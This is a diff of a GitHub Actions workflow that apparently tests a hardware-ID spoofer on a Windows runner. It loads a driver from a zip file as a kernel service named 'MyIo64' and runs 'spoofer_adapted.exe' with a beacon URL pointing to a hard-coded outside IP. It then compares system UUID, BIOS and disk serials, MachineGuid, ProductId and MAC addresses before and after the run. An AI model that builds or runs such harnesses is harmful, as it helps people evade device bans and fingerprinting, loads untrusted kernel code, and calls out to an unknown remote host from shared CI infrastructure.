@@ -2,40 +2,10 @@ name: spufme-spoofer-test
 on:
   workflow_dispatch:
 jobs:
-  orig-as-is:
-    runs-on: windows-latest
-    timeout-minutes: 5
-    name: spoofer-orig-as-is
-    steps:
-      - uses: actions/checkout@v4
-      - name: load-driver
-        shell: pwsh
-        run: |
-          Expand-Archive -Force -Path tests.zip -DestinationPath tests
-          Copy-Item tests\1fdb9b\driver.sys C:\Windows\Temp\MyIo64.sys -Force
-          sc.exe create MyIo64 type= kernel start= demand binPath= C:\Windows\Temp\MyIo64.sys 2>&1 | Out-Host
-          sc.exe start MyIo64 2>&1 | Out-Host
-          sc.exe query MyIo64 2>&1 | Out-Host
-          exit 0
-      - name: run-orig
-        shell: pwsh
-        run: |
-          $out = .\spoofer\spoofer_orig.exe 2>&1 | Out-String
-          "exit=$LASTEXITCODE"
-          "----- output -----"
-          $out
-          exit 0
-      - name: cleanup
-        if: always()
-        shell: pwsh
-        run: |
-          sc.exe stop MyIo64 2>&1 | Out-Host
-          sc.exe delete MyIo64 2>&1 | Out-Host
-          exit 0
   adapted:
     runs-on: windows-latest
-    timeout-minutes: 12
-    name: spoofer-adapted-real-abi
+    timeout-minutes: 15
+    name: spoofer-adapted-v2
     steps:
       - uses: actions/checkout@v4
       - name: load-driver
@@ -52,16 +22,19 @@ jobs:
         run: |
           "==== BEFORE ===="
           (Get-CimInstance Win32_ComputerSystemProduct | Select-Object UUID, IdentifyingNumber, Vendor | Format-List | Out-String).Trim()
-          (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Cryptography').MachineGuid
+          (Get-CimInstance Win32_BIOS | Select-Object SerialNumber, SMBIOSBIOSVersion | Format-List | Out-String).Trim()
+          "MachineGuid=" + (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Cryptography').MachineGuid
+          "ProductId=" + (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion').ProductId
           (Get-CimInstance Win32_DiskDrive | Select-Object Index, Model, SerialNumber | Format-Table | Out-String).Trim()
+          (Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object { $_.MACAddress } | Select-Object Description, MACAddress | Format-Table -AutoSize | Out-String).Trim()
           exit 0
       - name: run-adapted
         shell: pwsh
-        timeout-minutes: 6
+        timeout-minutes: 10
         run: |
           $psi = New-Object System.Diagnostics.ProcessStartInfo
           $psi.FileName = (Resolve-Path .\spoofer\spoofer_adapted.exe).Path
-          $psi.Arguments = '--beacon=http://95.85.238.18:8077/beacon?job=spoofer-adapted'
+          $psi.Arguments = '--beacon=http://95.85.238.18:8077/beacon?job=spoofer-v2'
           $psi.WorkingDirectory = (Get-Location).Path
           $psi.UseShellExecute = $false
           $psi.RedirectStandardOutput = $true
@@ -72,7 +45,7 @@ jobs:
           $so = $p.StandardOutput.ReadToEndAsync()
           $se = $p.StandardError.ReadToEndAsync()
           "started pid=$($p.Id)"
-          $exited = $p.WaitForExit(300000)
+          $exited = $p.WaitForExit(480000)
           "wait exited=$exited"
           if (-not $exited) { "TIMEOUT - killing"; & taskkill.exe /F /T /PID $p.Id 2>&1 | Out-Host; Start-Sleep -Milliseconds 500 }
           "exit=$($p.ExitCode)"
@@ -87,8 +60,13 @@ jobs:
         run: |
           "==== AFTER ===="
           (Get-CimInstance Win32_ComputerSystemProduct | Select-Object UUID, IdentifyingNumber, Vendor | Format-List | Out-String).Trim()
-          (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Cryptography').MachineGuid
+          (Get-CimInstance Win32_BIOS | Select-Object SerialNumber, SMBIOSBIOSVersion | Format-List | Out-String).Trim()
+          "MachineGuid=" + (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Cryptography').MachineGuid
+          "ProductId=" + (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion').ProductId
           (Get-CimInstance Win32_DiskDrive | Select-Object Index, Model, SerialNumber | Format-Table | Out-String).Trim()
+          (Get-CimInstance Win32_NetworkAdapterConfiguration | Where-Object { $_.MACAddress } | Select-Object Description, MACAddress | Format-Table -AutoSize | Out-String).Trim()
+          "NetworkAddress reg:"
+          Get-ChildItem 'HKLM:\SYSTEM\CurrentControlSet\Control\Class\{4d36e972-e325-11ce-bfc1-08002be10318}' -ErrorAction SilentlyContinue | ForEach-Object { $p = Get-ItemProperty $_.PSPath -ErrorAction SilentlyContinue; if ($p.NetworkAddress) { "$($_.PSChildName) $($p.DriverDesc) = $($p.NetworkAddress)" } }
           exit 0
       - name: cleanup
         if: always()
